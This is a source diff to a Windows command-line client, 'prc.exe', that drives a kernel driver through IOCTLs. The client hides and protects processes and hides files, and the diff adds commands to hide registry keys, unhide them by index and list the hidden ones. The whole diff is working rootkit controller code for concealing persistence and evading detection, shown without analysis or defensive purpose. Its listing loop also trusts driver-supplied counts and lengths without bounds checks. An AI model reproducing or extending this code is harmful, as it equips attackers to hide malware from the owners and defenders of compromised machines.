@@ -11,6 +11,9 @@
 #define IOCTL_PROTECT_PROCESS       CTL_CODE(0x8000, 0x0E11, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IOCTL_LIST_PROCESS_ENTRIES  CTL_CODE(0x8000, 0x0E12, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IOCTL_REMOVE_PROCESS_ENTRY  CTL_CODE(0x8000, 0x0E13, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_HIDE_REGISTRY         CTL_CODE(0x8000, 0x0E20, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_REMOVE_REGISTRY_ENTRY CTL_CODE(0x8000, 0x0E21, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_LIST_REGISTRY_ENTRIES CTL_CODE(0x8000, 0x0E22, METHOD_BUFFERED, FILE_ANY_ACCESS)
 
 struct ENTRY_OUTPUT
 {
@@ -23,6 +26,14 @@ struct REGISTER_INPUT
 {
 	ULONG PathBytesLength;
 	WCHAR Path[512];
+};
+
+struct REGISTRY_LIST_OUTPUT
+{
+	ULONG Count;
+	ULONG Indexes[32];
+	USHORT Lengths[32];
+	WCHAR Paths[32][520];
 };
 
 static DWORD FindByName(const wchar_t* Name)
@@ -61,10 +72,12 @@ int wmain(int argc, wchar_t** argv)
 	ULONG fileMode = 0;
 	const wchar_t* path = nullptr;
 	ENTRY_OUTPUT output{};
+	ULONG regMode = 0;
+	REGISTRY_LIST_OUTPUT regOutput{};
 
 	if (argc < 2)
 	{
-		wprintf(L"Usage: prc.exe [-fp path | -fl | -fr idx | -fa | -hp pid | -pp pid | -rp idx | -lp | -n name | -k pid]\n");
+		wprintf(L"Usage: prc.exe [-fp path | -fl | -fr idx | -fa | -hp pid | -pp pid | -rp idx | -lp | -n name | -k pid | -kp path | -kx idx | -kl]\n");
 		return 1;
 	}
 
@@ -75,6 +88,9 @@ int wmain(int argc, wchar_t** argv)
 	else if (_wcsicmp(argv[1], L"-fp") == 0 && argc > 2) { fileMode = 1; path = argv[2]; }
 	else if (_wcsicmp(argv[1], L"-fr") == 0 && argc > 2) { fileMode = 2; value = wcstoul(argv[2], nullptr, 10); }
 	else if (_wcsicmp(argv[1], L"-fa") == 0) { fileMode = 3; }
+	else if (_wcsicmp(argv[1], L"-kp") == 0 && argc > 2) { regMode = 1; path = argv[2]; }
+	else if (_wcsicmp(argv[1], L"-kx") == 0 && argc > 2) { regMode = 2; value = wcstoul(argv[2], nullptr, 10); }
+	else if (_wcsicmp(argv[1], L"-kl") == 0) { regMode = 3; }
 	else if (_wcsicmp(argv[1], L"-n") == 0 && argc > 2)
 	{
 		value = FindByName(argv[2]);
@@ -155,6 +171,61 @@ int wmain(int argc, wchar_t** argv)
 		}
 
 		wprintf(L"[+] Done\n");
+		CloseHandle(device);
+		return 0;
+	}
+
+	if (regMode != 0)
+	{
+		if (regMode == 1)
+		{
+			REGISTER_INPUT input{};
+			ULONG index = 0;
+
+			input.PathBytesLength = (ULONG)(wcslen(path) * sizeof(WCHAR));
+			wcsncpy_s(input.Path, path, _TRUNCATE);
+
+			if (!DeviceIoControl(device, IOCTL_HIDE_REGISTRY, &input, sizeof(input), &index, sizeof(index), &returned, nullptr))
+			{
+				wprintf(L"[!] IOCTL failed (%lu)\n", GetLastError());
+				CloseHandle(device);
+				return 4;
+			}
+
+			wprintf(L"[+] Index %lu\n", index);
+			CloseHandle(device);
+			return 0;
+		}
+
+		if (regMode == 2)
+		{
+			if (!DeviceIoControl(device, IOCTL_REMOVE_REGISTRY_ENTRY, &value, sizeof(value), &output, sizeof(output), &returned, nullptr))
+			{
+				wprintf(L"[!] IOCTL failed (%lu)\n", GetLastError());
+				CloseHandle(device);
+				return 4;
+			}
+
+			wprintf(L"[+] Removed %lu\n", value);
+			CloseHandle(device);
+			return 0;
+		}
+
+		if (!DeviceIoControl(device, IOCTL_LIST_REGISTRY_ENTRIES, nullptr, 0, &regOutput, sizeof(regOutput), &returned, nullptr))
+		{
+			wprintf(L"[!] IOCTL failed (%lu)\n", GetLastError());
+			CloseHandle(device);
+			return 4;
+		}
+
+		wprintf(L"Idx  Path\n");
+
+		for (ULONG i = 0; i < regOutput.Count; i++)
+		{
+			regOutput.Paths[i][regOutput.Lengths[i] / sizeof(WCHAR)] = 0;
+			wprintf(L"%3lu  %s\n", regOutput.Indexes[i], regOutput.Paths[i]);
+		}
+
 		CloseHandle(device);
 		return 0;
 	}
